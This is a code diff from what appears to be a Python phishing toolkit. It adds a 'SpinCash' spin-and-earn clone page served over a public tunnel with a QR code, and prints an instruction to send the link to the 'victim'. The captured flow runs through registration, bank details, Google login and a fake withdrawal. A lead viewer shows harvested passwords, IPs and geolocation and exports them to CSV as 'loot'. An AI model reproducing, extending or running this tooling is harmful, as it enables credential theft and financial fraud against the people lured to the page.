+            if dd.get("password"):
+                print(f"   {MAG}pass:{R} {B}{dd['password']}{R}")
+        print(f"\n {YEL}[n]{R} next  {YEL}[p]{R} prev  {YEL}[g]{R} goto  {YEL}[e]{R} export  {YEL}[Enter]{R} back")
+        c = ask("> ").lower()
+        if c == "n" and page < pages - 1:
+            page += 1
+        elif c == "p" and page > 0:
+            page -= 1
+        elif c == "g":
+            v = ask("page: ")
+            if v.isdigit() and 1 <= int(v) <= pages:
+                page = int(v) - 1
+        elif c == "e":
+            path = os.path.join(out_dir(), "spin_export_%s.csv" % datetime.now().strftime("%Y%m%d_%H%M%S"))
+            with open(path, "w", newline="", encoding="utf-8") as f:
+                wr = csv.writer(f)
+                wr.writerow(["ts", "step", "ip", "geo", "data"])
+                for r in rows:
+                    wr.writerow([r.get("ts"), r.get("step"), r.get("ip"),
+                                 json.dumps(r.get("geo") or {}), json.dumps(r.get("data") or {})])
+            print(f" {GRN}[+] {len(rows)} rows -> {path}{R}")
+            ask("Enter ...")
+        else:
+            return
+
+
+def spin_start():
+    port = ask_port(8095)
+    try:
+        srv = ThreadingHTTPServer(("0.0.0.0", port), SpinHandler)
+    except OSError as e:
+        print(f" {RED}[x] Port {port} unavailable: {e}{R}")
+        return
+    lan = _lan_ip()
+    box_title("SPINCASH LIVE", GRN)
+    kv("Local", "http://127.0.0.1:%d/" % port, kcolor=CYN, vcolor=GRN, width=12)
+    kv("LAN", "http://%s:%d/" % (lan, port), kcolor=CYN, vcolor=GRN, width=12)
+    print(f" {DIM}[*] auto link generate ho raha hai ...{R}")
+    pub = public_link(port)
+    if pub:
+        kv("PUBLIC", pub, kcolor=GRN, vcolor=GRN + B, width=12)
+    else:
+        print(f" {YEL}[!] tunnel fail - LAN link use karo{R}")
+    target = pub or "http://%s:%d/" % (lan, port)
+    print(f"\n {YEL}Yahi link victim ko bhejo:{R} {CYN}{target}{R}")
+    print(f" {DIM}Flow: spin -> register -> bank -> google -> withdraw{R}")
+    print(f" {DIM}Loot -> loot/   |   Leads -> dkm_results/spin_*.jsonl{R}")
+    print(f" {YEL}Ctrl+C se stop.{R}\n")
+    qr = _try_import("qrcode")
+    if qr:
+        try:
+            q = qr.QRCode(border=1)
+            q.add_data(target)
+            q.make()
+            q.print_ascii(invert=True)
+        except Exception:
+            pass
+    webbrowser.open(target)
+    try:
+        srv.serve_forever()
+    except KeyboardInterrupt:
+        print(f"\n {YEL}[!] Server stopped.{R}")
+    finally:
+        srv.server_close()
+    box_title("SESSION ENDED", YEL)
+    reg = sum(1 for s in SPIN_SESS.values() if "registered" in s["stage"])
+    goog = sum(1 for s in SPIN_SESS.values() if "google" in s["stage"])
+    kv("Visitors", len(SPIN_SESS), width=12)
+    kv("Registered", reg, width=12)
+    kv("Google", goog, width=12)
+    kv("Loot", "loot/", width=12)
+    SPIN_SESS.clear()
+
+
+def spin_menu():
+    while True:
+        module_header("SPIN", "spin & earn clone - wallet, bank, google, withdraw")
+        print(f" {YEL}[1]{R} Start page {DIM}(auto link + QR){R}")
+        print(f" {YEL}[2]{R} View leads {DIM}(n / p / g / e){R}")
+        print(f" {YEL}[0]{R} Back\n")
+        c = ask("Choice: ")
+        if c == "1":
+            spin_start()
+        elif c == "2":
+            spin_view_leads()
+        elif c == "0":
+            return
 
 # ----------------------------------------------------------------------
 # MAIN
@@ -2447,6 +3006,8 @@ def main():
             harvester_menu()
         elif choice == "5":
             wplog_start()
+        elif choice == "6":
+            spin_menu()
         elif choice == "0":
             print(f"\n  {CYN}Bye.{R}\n")
             break
@@ -2463,6 +3024,9 @@ if __name__ == "__main__":
         print(f"\n\n {CYN}Interrupted.{R}\n")
         sys.exit(0)
     finally:
-        for p in list(TUNNELS):
-            kill_proc(p)
-            
+        for p in TUNNELS:
+            try:
+                p.terminate()
+            except Exception:
+                pass
+                
